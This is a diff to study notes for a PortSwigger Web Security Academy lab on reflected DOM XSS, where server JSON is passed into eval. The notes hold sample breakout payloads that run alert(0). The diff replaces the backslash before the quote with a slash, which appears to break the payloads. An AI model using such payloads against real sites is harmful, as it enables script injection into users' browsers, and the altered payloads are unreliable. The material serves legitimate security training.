@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   XSS DOM Reflected notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code
@@ -129,9 +129,9 @@ The use of `eval('var searchResultsObj = ' + this.responseText)` is critical: if
 (These strings are intended to be placed in the part of the reflected response — they show how to get out of the structure and run `alert(0)`)
 
 ```javascript
-hello\"jordan
+hello/"jordan
 
-hello\"jordan}//
+hello/"jordan}//
 ```
 
 <figure><img src="../../.gitbook/assets/{054ACCD0-B64D-4861-AF2E-728642A60767}.png" alt=""><figcaption></figcaption></figure>
@@ -141,15 +141,15 @@ hello\"jordan}//
 By injecting one of the above strings into the reflected portion of the response, the `eval` will interpret the modified construction and run `alert(0)`, demonstrating client-side code execution via reflected DOM XSS.
 
 ```javascript
-hello\"*alert(0)}//
+hello/"*alert(0)}//
 ```
 
 ```javascript
-hello\"+alert(0)}//
+hello/"+alert(0)}//
 ```
 
 ```javascript
-hello\"-alert(0)}//
+hello/"-alert(0)}//
 ```
 
 <figure><img src="../../.gitbook/assets/{5CA3D033-70A2-46CB-A3CC-368013C79964}.png" alt=""><figcaption></figcaption></figure>
